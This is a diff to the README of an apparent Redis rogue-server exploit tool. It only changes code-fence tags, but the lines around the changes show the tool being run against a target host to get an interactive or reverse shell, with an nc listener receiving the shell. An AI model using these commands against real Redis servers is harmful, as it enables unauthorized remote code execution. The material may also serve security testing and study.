@@ -21,7 +21,7 @@ make
 
 Copy the .so file to same folder with `redis-rogue-server.py`.
 
-```
+```sh
 ➜ ./redis-rogue-server.py -h
 ______         _ _      ______                         _____                          
 | ___ \       | (_)     | ___ \                       /  ___|                         
@@ -49,7 +49,7 @@ Options:
 
 ### Interactive shell
 
-```
+```sh
 ➜ ./redis-rogue-server.py --rhost 127.0.0.1 --lhost 127.0.0.1
 ______         _ _      ______                         _____                          
 | ___ \       | (_)     | ___ \                       /  ___|                         
@@ -78,7 +78,7 @@ What do u want, [i]nteractive shell or [r]everse shell: i
 
 Invoke reverse shell:
 
-```
+```sh
 ➜ ./redis-rogue-server.py --rhost 127.0.0.1 --lhost 127.0.0.1
 ______         _ _      ______                         _____
 | ___ \       | (_)     | ___ \                       /  ___|
@@ -107,7 +107,7 @@ Reverse server port: 9999
 
 Receive reverse shell:
 
-```
+```sh
 ➜ nc -lvvp 9999
 Listening on [0.0.0.0] (family 0, port 9999)
 Connection from localhost.localdomain 39312 received!
